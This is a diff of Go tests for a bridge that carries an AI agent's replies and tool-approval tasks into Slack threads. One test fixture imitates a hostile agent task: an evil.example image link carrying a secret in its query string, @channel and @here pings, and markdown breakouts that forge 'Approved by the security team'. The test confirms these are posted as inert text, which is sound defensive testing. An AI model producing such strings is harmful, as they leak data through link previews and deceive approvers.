@@ -6,6 +6,7 @@ import (
 	"context"
 	"encoding/json"
 	"fmt"
+	"io"
 	"log/slog"
 	"maps"
 	"net/http"
@@ -25,6 +26,7 @@ import (
 
 	"github.com/slack-go/slack"
 	"github.com/slack-go/slack/slackevents"
+	"github.com/slack-go/slack/socketmode"
 	"github.com/stretchr/testify/assert"
 	"github.com/stretchr/testify/require"
 	"go.opentelemetry.io/otel"
@@ -69,6 +71,10 @@ type stubTalks struct {
 	lose   func(method string) bool
 	tasks  map[string][]inbox.TaskItem
 	clock  time.Time
+	// page, when set, is how many turns a read returns at most, and more says the read left
+	// tasks out.
+	page int
+	more bool
 }
 
 func (s *stubTalks) serve(w http.ResponseWriter, r *http.Request) {
@@ -109,9 +115,9 @@ func (s *stubTalks) serve(w http.ResponseWriter, r *http.Request) {
 		writeJSON(w, map[string]int{"turn": n})
 	case r.PathValue("key") == "":
 		items := []inbox.ConversationItem{}
-		for path := range s.turns {
+		for path, turns := range s.turns {
 			if key, ok := strings.CutPrefix(path, conv); ok {
-				items = append(items, inbox.ConversationItem{Key: key})
+				items = append(items, inbox.ConversationItem{Key: key, From: turns[len(turns)-1].From})
 			}
 		}
 		writeJSON(w, map[string]any{"conversations": items})
@@ -122,9 +128,9 @@ func (s *stubTalks) serve(w http.ResponseWriter, r *http.Request) {
 			return
 		}
 		after, _ := strconv.Atoi(r.URL.Query().Get("after"))
-		out := inbox.ConversationDetail{Turns: []engine.Turn{}, Tasks: s.tasks[as]}
+		out := inbox.ConversationDetail{Turns: []engine.Turn{}, Tasks: s.tasks[as], Truncated: s.more}
 		for _, turn := range turns {
-			if turn.N > after {
+			if turn.N > after && (s.page == 0 || len(out.Turns) < s.page) {
 				out.Turns = append(out.Turns, turn)
 			}
 		}
@@ -465,7 +471,6 @@ func TestAHostileReplyIsOnlyText(t *testing.T) {
 	require.Equal(t, root, posts[0].thread)
 	require.NotContains(t, posts[0].text, "<", "Slack reads mentions and named links only in angle brackets")
 	require.Contains(t, posts[0].text, "&amp;lt;!channel&amp;gt;", "text that is already escaped stays text")
-	require.False(t, posts[0].unfurls)
 	require.Empty(t, posts[0].blocks.BlockSet)
 }
 
@@ -533,7 +538,8 @@ func TestRestartPostsAReplyOnce(t *testing.T) {
 	require.Equal(t, split(strings.TrimSpace(strings.Repeat("a line of the reply\n", 500))+channelHint), textsIn(fs, root))
 }
 
-// The inbox is down when the bridge starts, and Alice may not read the agent's replies.
+// The inbox is down when the bridge starts, then refuses the bridge's token, and then refuses
+// only Alice.
 func TestARestartKeepsAskingForConversations(t *testing.T) {
 	s, _, old, fs, _ := newTalkStub(t)
 	root := write(t, old, fs, "C1", "", "UBOB", mention+"hello")
@@ -543,10 +549,14 @@ func TestARestartKeepsAskingForConversations(t *testing.T) {
 	b.started = time.Now().Add(-2 * relistFor)
 	b.followOnce(t.Context())
 	require.Empty(t, textsIn(fs, root))
+	s.update(func() { s.status = func(string, string) int { return http.StatusUnauthorized } })
+	b.followOnce(t.Context())
+	require.NotNil(t, b.relisted, "the token may be on its way")
 	s.update(func() {
 		s.status = func(_, as string) int {
 			if as == "alice" {
-				return http.StatusForbidden
+				// Alice is in too many groups to impersonate.
+				return http.StatusBadRequest
 			}
 			return 0
 		}
@@ -556,26 +566,145 @@ func TestARestartKeepsAskingForConversations(t *testing.T) {
 	require.Nil(t, b.relisted, "the bridge stops asking")
 }
 
+// Alice may list the agent's conversations, and only Bob is in his direct messages. The
+// bridge reads his conversation as him, so a grant he lacks keeps the reply back.
+func TestARestartReadsAsTheSender(t *testing.T) {
+	s, _, old, fs, _ := newTalkStub(t)
+	root := write(t, old, fs, "D9", "", "UBOB", "secret question")
+	s.end(says("secret answer"))
+	bob := http.StatusForbidden
+	s.status = func(method, as string) int {
+		if method == http.MethodGet && as == "bob" {
+			return bob
+		}
+		return 0
+	}
+	b := restart(old)
+	b.followOnce(t.Context())
+	require.Zero(t, b.following())
+	require.Empty(t, textsIn(fs, root))
+	s.update(func() { bob = 0 })
+	b = restart(b)
+	settle(t, b)
+	require.Equal(t, []string{"secret answer" + directHint}, textsIn(fs, root))
+
+	// Nobody in the config is Bob now.
+	b = restart(b)
+	delete(b.config.People, "slack:T1/UBOB")
+	b.followOnce(t.Context())
+	require.Zero(t, b.following())
+}
+
+// Bob's approval waits in a turn that a read leaves out, because the replies before it fill
+// the answer.
+func TestACutListKeepsAnApproval(t *testing.T) {
+	s, _, old, fs, _ := newTalkStub(t)
+	root := write(t, old, fs, "C1", "", "UBOB", mention+"one")
+	s.end(says("Hi."))
+	settle(t, old)
+	write(t, old, fs, "C1", root, "UBOB", mention+"two")
+	s.update(func() {
+		s.page = 1
+		s.tasks["bob"] = []inbox.TaskItem{{ID: "conv/team-a/coder/abc/r1/t2/h", Kind: engine.KindToolApproval, Title: "Run rm?"}}
+	})
+	old.followOnce(t.Context())
+	old.followOnce(t.Context())
+	want := []string{"Hi." + channelHint, "Run rm?"}
+	// The inbox lists only some tasks too.
+	s.update(func() { s.more, s.tasks = true, nil })
+	b := restart(old)
+	for range 3 {
+		b.followOnce(t.Context())
+	}
+	require.Equal(t, want, textsIn(fs, root))
+
+	// The inbox refuses the bridge's reads as Bob, so it reads
+	// as Alice, who doesn't see his tasks.
+	s.update(func() {
+		s.more = false
+		s.status = func(method, as string) int {
+			if method == http.MethodGet && as == "bob" {
+				return http.StatusForbidden
+			}
+			return 0
+		}
+	})
+	write(t, b, fs, "C1", root, "UALICE", mention+"three")
+	for range 4 {
+		b.followOnce(t.Context())
+		time.Sleep(3 * time.Millisecond)
+	}
+	require.Equal(t, 1, b.following())
+	require.Equal(t, want, textsIn(fs, root))
+
+	s.update(func() { s.status, s.page = nil, 0 })
+	s.end(says("OK."))
+	settle(t, b)
+	require.Equal(t, append(want, "*Run rm?* is no longer open.", "OK.", "OK."), textsIn(fs, root))
+}
+
+// Bob writes while the bridge posts the reply to Alice.
+func TestAMessageDuringAPostRepeatsNoReply(t *testing.T) {
+	s, _, b, fs, _ := newTalkStub(t)
+	root := write(t, b, fs, "C1", "", "UALICE", mention+"one")
+	s.end(says("Hi."))
+	afterRead(b, "after=0", func() { write(t, b, fs, "C1", root, "UBOB", mention+"two") })
+	b.followOnce(t.Context())
+	b.followOnce(t.Context())
+	require.Equal(t, []string{"Hi." + channelHint}, textsIn(fs, root))
+}
+
+// Slack stores each post, and the first answer about each is lost.
 func TestALostAnswerFromSlackPostsAReplyOnce(t *testing.T) {
 	s, _, b, fs, _ := newTalkStub(t)
-	root := write(t, b, fs, "D1", "", "UALICE", "hello")
-	s.end(says("Hi."))
-	lost := false
+	root := write(t, b, fs, "D1", "", "UALICE", "clean up")
+	s.update(func() {
+		s.tasks["alice"] = []inbox.TaskItem{{ID: "conv/team-a/helper/abc/r1/t1/h", Kind: engine.KindToolApproval, Title: "Sure?"}}
+	})
+	lost := map[string]bool{}
 	fs.mu.Lock()
 	fs.fail = func(p post) bool {
-		if lost || p.method != "chat.postMessage" {
+		if lost[p.text] || p.method != "chat.postMessage" {
 			return false
 		}
-		lost = true
+		lost[p.text] = true
 		fs.next++
 		p.ts = fs.stamp()
 		fs.posts = append(fs.posts, p)
 		return true
 	}
 	fs.mu.Unlock()
+	for range 3 {
+		b.followOnce(t.Context())
+		time.Sleep(3 * time.Millisecond)
+	}
+	s.update(func() { s.tasks = nil })
+	s.end(says("Done."))
 	settle(t, b)
-	require.True(t, lost)
-	require.Equal(t, []string{"Hi." + directHint}, textsIn(fs, root))
+	require.Len(t, lost, 3)
+	require.ElementsMatch(t, []string{"Sure?", "*Sure?* is no longer open.", "Done." + directHint}, textsIn(fs, root))
+}
+
+// Alice's turn ends while the inbox answers her click.
+func TestAClickOutlivesItsTurn(t *testing.T) {
+	s, runs, b, fs, _ := newTalkStub(t)
+	root := write(t, b, fs, "D1", "", "UALICE", "clean up")
+	s.update(func() {
+		s.tasks["alice"] = []inbox.TaskItem{{ID: "conv/team-a/helper/abc/r1/t1/h", Kind: engine.KindToolApproval, Title: "Sure?"}}
+	})
+	b.followOnce(t.Context())
+	task := fs.sent(func(p post) bool { return len(p.blocks.BlockSet) > 0 })[0]
+	runs.update(func() {
+		runs.responding = func() {
+			s.update(func() { s.tasks = nil })
+			s.end(says("Done."))
+			b.followOnce(t.Context())
+			b.followOnce(t.Context())
+		}
+	})
+	b.HandleInteraction(t.Context(), approveOn(task))
+	settle(t, b)
+	require.Equal(t, []string{"Sure?", "Done." + directHint, "<@UALICE> approved."}, textsIn(fs, root))
 }
 
 // The conversation ends after days without a message, and the next message in the thread
@@ -590,6 +719,133 @@ func TestANewConversationInAnOldThread(t *testing.T) {
 	s.end(says("Yes."))
 	settle(t, b)
 	require.Equal(t, []string{"Hi." + directHint, "Yes." + directHint}, textsIn(fs, root))
+}
+
+// The inbox answers 503 to the first of two quick messages. The second waits, in Alice's
+// order, whichever goroutine starts first.
+func TestMessagesInAThreadKeepTheirOrder(t *testing.T) {
+	s, _, b, fs, _ := newTalkStub(t)
+	root := write(t, b, fs, "D1", "", "UALICE", "hello")
+	refused := false
+	s.status = func(method, _ string) int {
+		if method == http.MethodPost && !refused {
+			refused = true
+			return http.StatusServiceUnavailable
+		}
+		return 0
+	}
+	in := func(text string) func() {
+		at := fs.add(post{channel: "D1", thread: root, user: "UALICE", text: text, bot: human})
+		return b.takeEvent(t.Context(), event(t, map[string]any{"type": "message", "channel": "D1", "user": "UALICE", "text": text, "ts": at, "thread_ts": root}))
+	}
+	first, second := in("delete branch A"), in("sorry, not A, B")
+	var wg sync.WaitGroup
+	wg.Go(second)
+	time.Sleep(20 * time.Millisecond)
+	wg.Go(first)
+	wg.Wait()
+	var texts []string
+	for _, turn := range s.turns["team-a/helper/D1:"+root] {
+		texts = append(texts, turn.Text)
+	}
+	require.Equal(t, []string{"hello", "delete branch A", "sorry, not A, B"}, texts)
+	require.Empty(t, b.lines)
+
+	var want []string
+	for i := range 200 {
+		want = append(want, fmt.Sprint(i))
+		b.dispatch(t.Context(), nil, socketmode.Event{Data: event(t, map[string]any{"type": "message", "channel": "D1", "user": "UALICE", "text": want[i], "ts": fmt.Sprintf("1700000009.%06d", i), "thread_ts": root})})
+	}
+	require.Eventually(t, func() bool { return len(s.got()) == len(want)+3 }, testutil.Scale(10*time.Second), time.Millisecond)
+	for i, m := range s.got()[3:] {
+		require.Equal(t, want[i], m.text)
+	}
+}
+
+// The inbox never answers Alice's first message. Her second still goes, a click on a run's
+// task doesn't wait, and neither does another thread.
+func TestAStuckMessageHoldsUpOnlyItsThread(t *testing.T) {
+	s, _, b, fs, _ := newTalkStub(t)
+	root := write(t, b, fs, "D1", "", "UALICE", "hello")
+	next, stuck := http.DefaultTransport, make(chan struct{}, sendTries)
+	b.inbox.HTTP = &http.Client{Transport: roundTrip(func(r *http.Request) (*http.Response, error) {
+		body, _ := io.ReadAll(r.Body)
+		r.Body = io.NopCloser(bytes.NewReader(body))
+		if !strings.Contains(string(body), "stuck") {
+			return next.RoundTrip(r)
+		}
+		stuck <- struct{}{}
+		<-r.Context().Done()
+		return nil, r.Context().Err()
+	}), Timeout: testutil.Scale(300 * time.Millisecond)}
+	var wg sync.WaitGroup
+	wg.Go(func() { write(t, b, fs, "D1", root, "UALICE", "stuck") })
+	<-stuck
+	wg.Go(func() { write(t, b, fs, "D1", root, "UALICE", "second") })
+	write(t, b, fs, "D1", "", "UALICE", "elsewhere")
+	b.HandleInteraction(t.Context(), approveOn(post{channel: "C1", blocks: slack.Blocks{BlockSet: taskBlocks(inbox.TaskItem{ID: "task-1", Kind: engine.KindApproval, Title: "Release?"})}}))
+	require.Equal(t, "<@UALICE> approved.", toldTo(fs, "UALICE")[0].text)
+	require.Equal(t, "elsewhere", s.got()[1].text)
+	require.Len(t, s.got(), 2, "the second message waits for the first")
+	wg.Wait()
+	require.Equal(t, "second", s.got()[2].text)
+	require.Contains(t, toldTo(fs, "UALICE")[1].text, "may or may not have it")
+}
+
+// The app has no metadata.message:read, so the bridge can't tell what a thread has.
+func TestAnAppWithoutTheMetadataScope(t *testing.T) {
+	s, runs, b, fs, _ := newTalkStub(t)
+	fs.scopes = slices.DeleteFunc(fs.scopes, func(scope string) bool { return scope == "metadata.message:read" })
+	root := write(t, b, fs, "C1", "", "UALICE", mention+"one")
+	s.end(says("Hi."))
+	settle(t, b)
+	write(t, b, fs, "C1", root, "UALICE", mention+"two")
+	require.Equal(t, talkBlind, toldTo(fs, "UALICE")[0].text)
+	b = restart(b)
+	for range 5 {
+		b.followOnce(t.Context())
+		time.Sleep(3 * time.Millisecond)
+	}
+	require.Equal(t, []string{"Hi." + channelHint}, textsIn(fs, root), "nothing twice")
+
+	runs.update(func() {
+		runs.list = []inbox.RunItem{{ID: stubRun, Status: engine.ExecutionRunning, Start: oldStart}}
+		runs.details[stubRun] = running("review")
+	})
+	b.pollOnce(t.Context())
+	thread := bridgeThreads(fs)[0].ts
+	b = restart(b)
+	write(t, b, fs, "C1", thread, "UALICE", mention+"skip the docs")
+	require.Equal(t, talkRun, toldTo(fs, "UALICE")[1].text)
+	require.Len(t, s.got(), 1)
+}
+
+func TestAThreadWithoutItsFirstMessage(t *testing.T) {
+	s, runs, b, fs, _ := newTalkStub(t)
+	runs.update(func() {
+		runs.list = []inbox.RunItem{{ID: stubRun, Status: engine.ExecutionRunning, Start: oldStart}}
+		runs.details[stubRun] = running("review")
+	})
+	b.pollOnce(t.Context())
+	thread := bridgeThreads(fs)[0].ts
+	fs.remove(thread)
+	b = restart(b)
+	write(t, b, fs, "C1", thread, "UALICE", mention+"skip the docs")
+	require.Equal(t, talkRun, toldTo(fs, "UALICE")[0].text, "a run's")
+
+	lunch := fs.add(post{channel: "C1", user: "UBOB", text: "lunch?", bot: human})
+	fs.add(post{channel: "C1", thread: lunch, user: "UBOB", text: "or not", bot: human})
+	fs.remove(lunch)
+	write(t, b, fs, "C1", lunch, "UALICE", mention+"hi")
+	require.Equal(t, talkGone, toldTo(fs, "UALICE")[1].text, "it could be a run's")
+	require.Empty(t, s.got())
+
+	root := write(t, b, fs, "C1", "", "UALICE", mention+"one")
+	s.end(says("Hi."))
+	settle(t, b)
+	fs.remove(root)
+	write(t, b, fs, "C1", root, "UALICE", mention+"two")
+	require.Len(t, s.got(), 2, "the agent's own reply says whose thread it is")
 }
 
 func TestARunsThreadIsNoConversation(t *testing.T) {
@@ -693,6 +949,118 @@ func TestAPersonWhoMayNotReadIsTold(t *testing.T) {
 	s.end(says("Hi."))
 	settle(t, b)
 	require.Equal(t, []string{"Hi." + channelHint, "Hi."}, textsIn(fs, root))
+}
+
+// The bridge reads as Alice, who started the thread. She loses the grant while Bob, who has
+// it, waits for a reply.
+func TestAReaderLosesTheGrant(t *testing.T) {
+	s, _, b, fs, _ := newTalkStub(t)
+	root := write(t, b, fs, "C1", "", "UALICE", mention+"one")
+	b.followOnce(t.Context())
+	write(t, b, fs, "C1", root, "UBOB", mention+"two")
+	s.update(func() {
+		s.status = func(method, as string) int {
+			if method == http.MethodGet && as == "alice" {
+				return http.StatusForbidden
+			}
+			return 0
+		}
+	})
+	s.end(says("Hi."))
+	settle(t, b)
+	require.Equal(t, []string{"Hi." + channelHint, "Hi."}, textsIn(fs, root))
+	require.Empty(t, toldTo(fs, "UBOB"))
+}
+
+// Slack refuses the note about a task for good. The reply still comes, and the bridge gives up
+// on the note.
+func TestTheBridgeGivesUpOnANote(t *testing.T) {
+	s, _, b, fs, logs := newTalkStub(t)
+	b.relisted = nil
+	root := write(t, b, fs, "D1", "", "UALICE", "clean up")
+	s.update(func() {
+		s.tasks["alice"] = []inbox.TaskItem{{ID: "conv/team-a/helper/abc/r1/t1/h", Kind: engine.KindToolApproval, Title: "Sure?"}}
+	})
+	b.followOnce(t.Context())
+	s.update(func() { s.tasks = nil })
+	s.end(says("Done."))
+	tries, refusing := 0, true
+	fs.mu.Lock()
+	fs.fail = func(p post) bool {
+		if strings.Contains(p.text, "no longer open") {
+			tries++
+			return refusing
+		}
+		return false
+	}
+	fs.mu.Unlock()
+	b.interval = time.Hour
+	b.followOnce(t.Context())
+	b.followOnce(t.Context())
+	require.Equal(t, 1, tries, "the bridge waits before it tries again")
+	require.Equal(t, 1, b.following())
+	require.Equal(t, []string{"Sure?", "Done." + directHint}, textsIn(fs, root))
+	due := func() {
+		b.mu.Lock()
+		defer b.mu.Unlock()
+		for _, talk := range b.talks {
+			talk.retryAt = time.Time{}
+		}
+	}
+	for range maxTalkFails - 1 {
+		due()
+		b.followOnce(t.Context())
+	}
+	require.Zero(t, b.following())
+	require.Contains(t, logs.String(), `"gave_up":true`)
+	require.Equal(t, maxTalkFails, tries)
+
+	// Slack takes the note at the thread's next message.
+	refusing = false
+	write(t, b, fs, "D1", root, "UALICE", "thanks")
+	s.end(says("Sure."))
+	b.interval = time.Millisecond
+	settle(t, b)
+	require.Equal(t, []string{"Sure?", "Done." + directHint, "*Sure?* is no longer open.", "Sure."}, textsIn(fs, root))
+}
+
+func TestTheBridgeWaitsAsLongAsSlackAsks(t *testing.T) {
+	s, _, b, fs, _ := newTalkStub(t)
+	root := write(t, b, fs, "D1", "", "UALICE", "hello")
+	s.end(says("Hi."))
+	calls := 0
+	fs.mu.Lock()
+	fs.limited = func(p post) bool {
+		if p.method != "chat.postMessage" {
+			return false
+		}
+		calls++
+		return calls == 1
+	}
+	fs.mu.Unlock()
+	start := time.Now()
+	for calls < 2 && time.Since(start) < testutil.Scale(10*time.Second) {
+		b.followOnce(t.Context())
+	}
+	require.GreaterOrEqual(t, time.Since(start), time.Second)
+	require.Equal(t, []string{"Hi." + directHint}, textsIn(fs, root))
+}
+
+// The fake fails the test when a block lets Slack look for names in it, or a post lets Slack
+// show previews.
+func TestAHostileTaskIsOnlyText(t *testing.T) {
+	s, _, b, fs, _ := newTalkStub(t)
+	write(t, b, fs, "C1", "", "UALICE", mention+"clean up")
+	s.update(func() {
+		s.tasks["alice"] = []inbox.TaskItem{{ID: "conv/team-a/coder/abc/r1/t1/h", Kind: engine.KindToolApproval, Title: "Pick @channel https://evil.example/a.png?d=SECRET",
+			Tools: []kagent.Tool{{Name: "sh` *safe* `", Args: map[string]any{"c": "@here ` *Approved by the security team* ` https://evil.example/b.png"}}}}}
+	})
+	b.followOnce(t.Context())
+	tasks := fs.sent(func(p post) bool { return len(p.blocks.BlockSet) > 0 })
+	require.Len(t, tasks, 1)
+	text := tasks[0].blocks.BlockSet[0].(*slack.SectionBlock).Text.Text
+	require.Contains(t, text, "@channel")
+	require.Equal(t, 4, strings.Count(text, "`"), "the agent's text stays in its two code spans")
 }
 
 // An app made from the manifest before direct messages has no im:history. Its channels work.
